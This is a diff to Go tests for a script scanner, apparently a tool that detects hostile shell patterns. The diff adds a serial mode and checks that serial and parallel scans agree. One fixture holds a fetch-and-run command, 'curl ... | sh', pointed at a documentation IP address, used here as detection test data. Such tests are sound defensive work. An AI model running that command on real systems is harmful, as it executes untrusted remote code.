@@ -48,8 +48,11 @@ func TestScanScriptsIsTheSameInParallel(t *testing.T) {
 	if len(want) < 4 {
 		t.Fatalf("the fixture must match several vectors: %+v", want)
 	}
+	if got := scanScripts(scripts, true); !reflect.DeepEqual(want, got) {
+		t.Fatalf("serial results differ:\n%+v\n%+v", want, got)
+	}
 	for range 20 {
-		if got := scanScripts(scripts); !reflect.DeepEqual(want, got) {
+		if got := scanScripts(scripts, false); !reflect.DeepEqual(want, got) {
 			t.Fatalf("results differ:\n%+v\n%+v", want, got)
 		}
 	}
@@ -60,7 +63,7 @@ func TestScanScriptsIsTheSameInParallel(t *testing.T) {
 func TestFirstScriptWinsAClassInParallel(t *testing.T) {
 	pad := strings.Repeat("# padding\n", parallelFrom/10+1)
 	body := "curl -s http://198.51.100.1/x | sh\n"
-	got := scanScripts([]scriptSource{{name: "first", body: pad + body}, {name: "second", body: pad + body}})
+	got := scanScripts([]scriptSource{{name: "first", body: pad + body}, {name: "second", body: pad + body}}, false)
 	seen := map[string]bool{}
 	for _, f := range got {
 		if seen[f.Class] {
